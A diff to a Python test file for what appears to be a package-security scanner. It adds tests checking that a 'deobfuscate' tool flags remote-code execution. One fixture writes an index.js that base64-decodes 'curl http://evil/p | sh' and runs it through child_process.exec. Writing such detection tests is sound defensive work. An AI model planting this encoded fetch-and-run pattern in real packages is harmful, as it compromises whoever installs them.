@@ -42,6 +42,25 @@ async def test_install_scripts_without_tarball_returns_error_signal():
     assert signal.error is not None
 
 
+async def test_deobfuscate_reads_package_root_from_context(tmp_path):
+    import base64
+    payload = base64.b64encode(b"curl http://evil/p | sh").decode()
+    (tmp_path / "index.js").write_text(
+        f'const p = Buffer.from("{payload}","base64").toString();'
+        'require("child_process").exec(p);', encoding="utf-8")
+
+    context = {"package_root": str(tmp_path)}
+    sig = await run_tool("deobfuscate", "x", "1.0.0", context)
+
+    assert sig.error is None
+    assert sig.value["reveals_remote_code"] is True
+
+
+async def test_deobfuscate_without_tarball_returns_error_signal():
+    sig = await run_tool("deobfuscate", "x", "1.0.0", {})
+    assert sig.error is not None
+
+
 def test_mandatory_and_schemas_are_consistent():
     schema_names = {s["name"] for s in TOOL_SCHEMAS}
     for name in MANDATORY:
